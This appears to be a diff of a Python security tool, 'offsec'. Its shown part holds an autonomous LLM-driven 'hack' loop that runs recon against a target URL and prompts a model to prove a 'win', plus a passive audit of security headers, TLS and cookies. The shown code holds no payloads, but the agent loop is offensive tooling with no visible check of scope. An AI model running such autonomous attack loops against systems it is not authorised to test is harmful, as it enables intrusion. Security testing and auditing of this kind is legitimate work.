+                  + "\n\nYou are out of rounds. Emit JSON ONLY: "
+                    '{"think": "<one sentence>", "win": "<the single strongest proven finding, '
+                    'with its evidence>"} — pick the best thing you actually PROVED, '
+                    'not the most interesting thing you only suspected.')
+        text, usage, _ = call_llm(prompt, model, 900, system=HACK_SYSTEM)
+        move = extract_json(text) or {}
+        done = move.get("win") or (transcript[-1].split("think: ", 1)[-1].split("\n", 1)[0]
+                                  if "think: " in transcript[-1] else None)
+        transcript.append(f"### close\nthink: {move.get('think', '')}\nWIN: {done}")
+
+    out = {"profile": profile, "battery": checks, "rounds": len(transcript),
+           "win": done, "transcript": transcript, "model": model,
+           "generated_at": dt.datetime.now().isoformat(timespec="seconds")}
+    md_path = None
+    if do_save:
+        os.makedirs(REPORT_DIR, exist_ok=True)
+        stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
+        ev_path = os.path.join(REPORT_DIR, f"{label}-hack-{stamp}.json")
+        md_path = os.path.join(REPORT_DIR, f"{label}-hack-{stamp}.md")
+        with open(ev_path, "w") as f:
+            json.dump({"evidence": ev, "hack": out}, f, indent=1, ensure_ascii=False)
+        with open(md_path, "w") as f:
+            f.write(f"# offsec hack — {root}  ·  profile `{profile}`\n\n")
+            f.write(f"**Win:** {done or '(no win declared)'}\n\n## Checks that fired\n\n")
+            for c in checks:
+                f.write(f"- `{c['verdict']}` **{c['check']}** — {c['evidence']} `{c['target']}`\n")
+            f.write("\n## Transcript\n\n")
+            for t in out["transcript"]:
+                f.write(f"{t}\n\n")
+            f.write(f"\n---\n_evidence: `{ev_path}` · model `{model}` · {out['generated_at']}_\n")
+        if verbose:
+            print(f"[save] {md_path}", file=sys.stderr)
+    return ev, out
+
+
+def hack_main(argv):
+    ap = argparse.ArgumentParser(prog="offsec hack",
+                                 description="autonomous hack loop: recon -> battery -> prove it")
+    ap.add_argument("url")
+    ap.add_argument("--rounds", type=int, default=8)
+    ap.add_argument("--model", default=MODEL)
+    ap.add_argument("--quick", action="store_true")
+    ap.add_argument("--no-llm", action="store_true", help="battery only, no agent loop")
+    a = ap.parse_args(argv)
+    if a.no_llm:
+        ev = recon(a.url, a.quick)
+        profile, checks = battery(ev["root"], ev)
+        print(json.dumps({"profile": profile, "battery": checks}, indent=1, ensure_ascii=False))
+        return
+    ev, out = hack(a.url, rounds=a.rounds, model=a.model, quick=a.quick)
+    print(f"\n=== WIN: {out['win']}")
+    print(f"=== rounds: {out['rounds']} · profile: {out['profile']}")
+    for t in out["transcript"]:
+        print("\n" + t)
+
+
+def hdr_main(argv):
+    ap = argparse.ArgumentParser(prog="offsec hdr",
+                                 description="security headers + TLS + cookie audit (no LLM)")
+    ap.add_argument("url")
+    ap.add_argument("--json", help="dump evidence JSON here")
+    ap.add_argument("--timeout", type=float, default=12.0)
+    a = ap.parse_args(argv)
+
+    bare = "://" not in a.url
+    url = a.url if not bare else "https://" + a.url
+
+    def fetch(u):
+        req = urllib.request.Request(u, headers={"User-Agent": UA})
+        try:
+            with urllib.request.urlopen(req, timeout=a.timeout) as r:
+                raw = r.getheaders()                  # list of pairs: multi set-cookie aman
+                return raw, r.status, r.geturl()
+        except urllib.error.HTTPError as e:
+            return (list(e.headers.items()) if e.headers else []), e.code, u
+
+    try:
+        raw, status, final_url = fetch(url)
+    except Exception as e:
+        if not bare:
+            sys.exit("hdr: %s: %s" % (type(e).__name__, e))
+        try:  # dev server lokal sering http doang
+            url = "http://" + a.url
+            raw, status, final_url = fetch(url)
+        except Exception as e2:
+            sys.exit("hdr: %s / %s: %s" % (type(e).__name__, type(e2).__name__, e2))
+
+    headers = {k.lower(): v for k, v in raw}
+    set_cookies = [v for k, v in raw if k.lower() == "set-cookie"]
+
+    host = urllib.parse.urlparse(final_url).hostname or url
+    checks = []  # (name, verdict ok|warn|miss, detail)
+
+    def chk(name, verdict, detail=""):
+        checks.append((name, verdict, detail))
+
+    # HSTS
+    hsts = headers.get("strict-transport-security", "")
+    if hsts:
+        m = re.search(r"max-age=(\d+)", hsts)
+        ma = int(m.group(1)) if m else 0
+        sub = "includesubdomains" in hsts.lower()
+        pre = "preload" in hsts.lower()
+        if ma >= 31536000 and sub:
+            chk("HSTS", "ok", "max-age=%d%s%s" % (ma, "; includeSubDomains" if sub else "", "; preload" if pre else ""))
+        elif ma >= 15552000:
+            chk("HSTS", "warn", "max-age=%d (%d thn)%s" % (ma, ma // 31536000, "" if sub else " · includeSubDomains kurang"))
+        else:
+            chk("HSTS", "warn", "max-age=%d pendek (<6 bln)" % ma)
+    else:
+        chk("HSTS", "miss", "header ga ada")
+
+    # CSP
+    csp = headers.get("content-security-policy", "")
+    cro = headers.get("content-security-policy-report-only", "")
+    if csp:
+        weak = [w for w in ("unsafe-inline", "unsafe-eval") if w in csp]
+        if re.search(r"script-src[^;]*\*", csp) or "default-src *".replace(" ", "") in csp.replace(" ", ""):
+            weak.append("wildcard")
+        chk("CSP", "warn" if weak else "ok", ("lemah: " + ", ".join(weak)) if weak else "policy ada, ga ketangkep wildcard/unsafe")
+    elif cro:
+        chk("CSP", "warn", "report-only aja (ga enforce)")
+    else:
+        chk("CSP", "miss", "header ga ada")
+
+    # nosniff
+    xcto = headers.get("x-content-type-options", "")
+    chk("X-Content-Type-Options", "ok" if "nosniff" in xcto.lower() else "miss", xcto or "ga ada")
+
+    # clickjacking
+    xfo = headers.get("x-frame-options", "")
+    fa = bool(csp and "frame-ancestors" in csp)
+    if xfo or fa:
+        chk("X-Frame-Options", "ok" if xfo.upper() in ("DENY", "SAMEORIGIN") else "warn",
+            xfo or "csp frame-ancestors ada")
+    else:
+        chk("X-Frame-Options", "miss", "ga ada (clickjacking terbuka)")
+
+    # referrer + permissions policy
+    rp = headers.get("referrer-policy", "")
+    chk("Referrer-Policy", "ok" if rp else "miss", rp or "ga ada")
+    pp = headers.get("permissions-policy", "")
+    chk("Permissions-Policy", "ok" if pp else "miss", pp or "ga ada")
+
+    # cookies
+    for sc in set_cookies:
+        name = sc.split("=")[0].strip() or "?"
+        low = sc.lower()
+        flags = []
+        if "; secure" in low or low.startswith("secure"):
+            flags.append("Secure")
+        if "httponly" in low:
+            flags.append("HttpOnly")
+        sm = re.search(r"samesite=(\w+)", low)
+        if sm:
+            flags.append("SameSite=" + sm.group(1))
+        miss = [f for f in ("Secure", "HttpOnly", "SameSite")
+                if not any(x == f or x.startswith(f + "=") for x in flags)]
+        chk("Cookie " + name[:24], "ok" if not miss else "warn",
+            ", ".join(flags) + ("" if not miss else " | kurang: " + ",".join(miss)))
+
+    # disclosure
+    srv = headers.get("server", "")
+    if srv:
+        leak = bool(re.search(r"/\d", srv))
+        chk("Server", "warn" if leak else "ok", srv + (" (versi bocor)" if leak else ""))
+    xp = headers.get("x-powered-by", "")
+    chk("X-Powered-By", "warn" if xp else "ok", xp or "ga bocor")
+
+    # TLS
+    tls = tls_info(host) if final_url.startswith("https") else {"error": "non-TLS (http)"}
+    if "error" not in tls:
+        dl = tls.get("days_left")
+        v, det = "ok", "%s · %s" % (tls.get("version"), tls.get("cipher"))
+        if dl is not None:
+            det += " · cert %d hari lagi" % dl
+            if dl < 21:
+                v = "miss"
+            elif dl < 45:
+                v = "warn"
+        chk("TLS", v, det)
+    else:
+        chk("TLS", "miss", tls["error"])
+
+    # score (warn dibobot 0.5 — miss yang ngitung penuh)
+    scored = [c for c in checks if c[1] in ("ok", "warn", "miss")]
+    ok_n = sum(1 for c in scored if c[1] == "ok")
+    warn_n = sum(1 for c in scored if c[1] == "warn")
+    pct = 100.0 * (ok_n + 0.5 * warn_n) / max(1, len(scored))
+    grade = "A" if pct >= 90 else "B" if pct >= 75 else "C" if pct >= 60 else "D" if pct >= 40 else "F"
+
+    print("[hdr] %s (final %s, HTTP %d)" % (url, final_url, status))
+    icon = {"ok": "OK  ", "warn": "WARN", "miss": "MISS"}
+    for name, v, det in checks:
+        print("  %s %-24s %s" % (icon[v], name, det))
+    print("  score %d/%d ok (%d warn) = %d%% = %s" % (ok_n, len(scored), warn_n, round(pct), grade))
+
+    if a.json:
+        with open(a.json, "w") as f:
+            json.dump({"target": url, "final_url": final_url, "status": status,
+                       "headers": headers,
+                       "checks": [{"name": n, "verdict": v, "detail": d} for n, v, d in checks],
+                       "tls": tls,
+                       "score": {"ok": ok_n, "total": len(scored), "warn": warn_n,
+                                 "pct": round(pct), "grade": grade},
+                       "generated_at": dt.datetime.now().isoformat(timespec="seconds")},
+                      f, indent=1, ensure_ascii=False)
+        print("[save] %s" % a.json, file=sys.stderr)
+
+
+def main():
+    if len(sys.argv) > 1 and sys.argv[1] in ("save", "gen", "list", "find", "show", "rm", "stats", "fire"):
+        lib_main(sys.argv[1:])
+        return
+    if len(sys.argv) > 1 and sys.argv[1] == "scan":
+        return scan_main(sys.argv[2:])
+    if len(sys.argv) > 1 and sys.argv[1] == "verify":
+        return verify_main(sys.argv[2:])
+    if len(sys.argv) > 1 and sys.argv[1] == "hack":
+        return hack_main(sys.argv[2:])
+    if len(sys.argv) > 1 and sys.argv[1] == "hdr":
+        return hdr_main(sys.argv[2:])
+
+    ap = argparse.ArgumentParser(description="offensive recon + attack chain via Bansos")
+    ap.add_argument("url", nargs="?", help="target URL or host")
+    ap.add_argument("--quick", action="store_true", help="fewer probes, skip banner grab")
+    ap.add_argument("--model", default=MODEL)
+    ap.add_argument("--json", help="also dump model output as JSON here")
+    ap.add_argument("--from-json", help="skip recon, read evidence from this file")
+    ap.add_argument("--no-llm", action="store_true", help="recon only, no model call")
+    ap.add_argument("--api", default=API)
+    a = ap.parse_args()
+
+    if a.from_json:
+        with open(a.from_json) as f:
+            data = json.load(f)
+        ev = data.get("evidence", data)
+    elif a.url:
+        ev = recon(a.url, a.quick)
+        print(f"[recon] {ev['host']} — {ev['elapsed_s']}s, {len(ev['probes'])} probes", file=sys.stderr)
+        if a.no_llm:
+            print(json.dumps(ev, indent=1, ensure_ascii=False))
+            return
+    else:
+        ap.error("need a URL or --from-json")
+
+    prompt = build_prompt(ev)
+    print(f"[llm] {a.model} · prompt {len(prompt)} chars", file=sys.stderr)
+    plan, usage, reasoning = call_llm(prompt, a.model)
+    out = {"plan": plan, "usage": usage, "model": a.model,
+           "generated_at": dt.datetime.now().isoformat(timespec="seconds"),
+           "reasoning_chars": len(reasoning or "")}
+    ev_path, md_path = save(ev, out, urllib.parse.urlparse(ev["target"]).netloc.split(":")[0])
+    print(f"[save] {md_path}", file=sys.stderr)
+    print(f"[usage] {usage}", file=sys.stderr)
+    print(plan)
+    if a.json:
+        with open(a.json, "w") as f:
+            json.dump({"evidence": ev, "output": out}, f, indent=1, ensure_ascii=False)
+
+
+if __name__ == "__main__":
+    main()
